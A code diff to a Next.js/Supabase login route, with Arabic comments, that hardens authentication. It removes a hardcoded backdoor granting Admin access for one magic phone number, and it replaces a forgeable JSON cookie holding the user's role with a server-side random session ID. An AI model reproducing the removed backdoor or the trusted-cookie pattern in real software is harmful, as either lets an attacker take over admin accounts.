@@ -2,6 +2,7 @@ export const dynamic = "force-dynamic";
 import { NextResponse } from "next/server";
 import { getSupabase as getSupabaseLib } from "@/lib/supabase";
 import { cookies } from 'next/headers';
+import { randomUUID } from "crypto";
 
 function getSupabase() {
   return getSupabaseLib();
@@ -45,12 +46,7 @@ export async function POST(req) {
 
     if (usersError) console.error("Login users error:", usersError.message);
 
-    let finalUser = users?.[0]
-
-    if(!finalUser && phoneStr === '03177653'){
-      const { data } = await supabase.from('users').select(USER_COLS).eq('User ID','Admin').maybeSingle()
-      finalUser = data
-    }
+        let finalUser = users?.[0]
 
     if (!finalUser) return NextResponse.json({ success: false, message: "رقم غير موجود" }, { status: 401 });
 
@@ -97,24 +93,33 @@ export async function POST(req) {
         taxiData = driver
       }
 
+            // جديد - توليد الجلسة - السيرفر هو يلي بيولدا - متل الزبون
+      const sessionId = randomUUID();
+      const expiresAt = new Date(Date.now() + 8 * 60 * 60 * 1000).toISOString();
+
+      const { error: sessionError } = await supabase.from('sessions').insert({
+        id: sessionId,
+        user_id: finalUser['User ID'],
+        type: 'admin',
+        expires_at: expiresAt,
+        created_at: new Date().toISOString(),
+      });
+
+      if (sessionError) {
+        console.error("Login admin session error:", sessionError.message);
+        return NextResponse.json({ success: false, message: "خطأ في إنشاء الجلسة - حاول مرة تانية" }, { status: 500 });
+      }
+
       const cookieStore = await cookies();
       cookieStore.set('admin_session', JSON.stringify({
-        userId: finalUser['User ID'],
-        name: finalUser.Name,
-        phone: phoneStr,
-        role: role,
-        AcceptedTerms: acceptedTerms,
-        storeId: finalUser['Store ID'] || null,
-        area: finalUser.Area || null,
-        relatedId: finalUser['Related ID'] || null,
-        Taxi_ID: finalUser['Taxi_ID'] || null,
-        taxiId: finalUser['Taxi_ID'] || null,
-        engine_cc: taxiData?.engine_cc || '1500',
-        vehicle_type: taxiData?.vehicle_type || 'car',
-        car_type: taxiData?.car_type || null,
-        car_color: taxiData?.car_color || null,
-        seats: taxiData?.seats || 4,
-      }), { httpOnly: true, secure: false, sameSite: 'lax', path: '/', maxAge: 60*60*8 });
+        sessionId: sessionId,
+      }), {
+        httpOnly: true,
+        secure: process.env.NODE_ENV === 'production',
+        sameSite: 'lax',
+        path: '/',
+        maxAge: 60 * 60 * 8
+      });
 
       let redirectTo;
       if (acceptedTerms!== "TRUE") {
